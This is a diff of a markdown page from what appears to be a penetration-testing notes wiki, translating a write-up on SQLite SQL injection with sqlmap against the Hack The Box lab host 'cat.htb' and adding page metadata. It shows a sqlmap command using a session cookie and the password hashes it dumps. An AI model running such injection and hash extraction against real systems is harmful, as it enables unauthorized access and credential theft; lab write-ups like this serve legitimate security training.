@@ -1,14 +1,38 @@
 ---
+description: >-
+  SQLite SQL injection testing with SQLMap, including request capture, DBMS targeting, and data extraction.
 icon: database
+tags:
+  - sqlmap
+  - sqlite
+  - sql-injection
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: false
+  actions:
+    visible: true
 ---
 
-# Injection SQL (SQLite) - SQLMap
+# SQLite SQL Injection with SQLMap
 
 ## Injection SQL (SQLite)
 
 <figure><img src="../../.gitbook/assets/image (2936).png" alt=""><figcaption></figcaption></figure>
 
-Avec un accès admin, on lance `sqlmap` sur un formulaire vulnérable
+With admin access, launch `sqlmap` on a vulnerable form
 
 {% code overflow="wrap" %}
 ```bash
@@ -18,9 +42,9 @@ sqlmap -u "http://cat.htb/accept_cat.php" --cookie="PHPSESSID=i4cao7dtdfk1bs713p
 
 <figure><img src="../../.gitbook/assets/image (2937).png" alt=""><figcaption></figcaption></figure>
 
-**Récupération des hashes**
+**Hash recovery**
 
-On obtient les **hashs des mots de passe** des utilisateurs. Voici quelques exemples :
+This returns the users' **password hashes**. Here are a few examples:
 
 ```
 d1bbba3670feb9435c9841e46e60ee2f
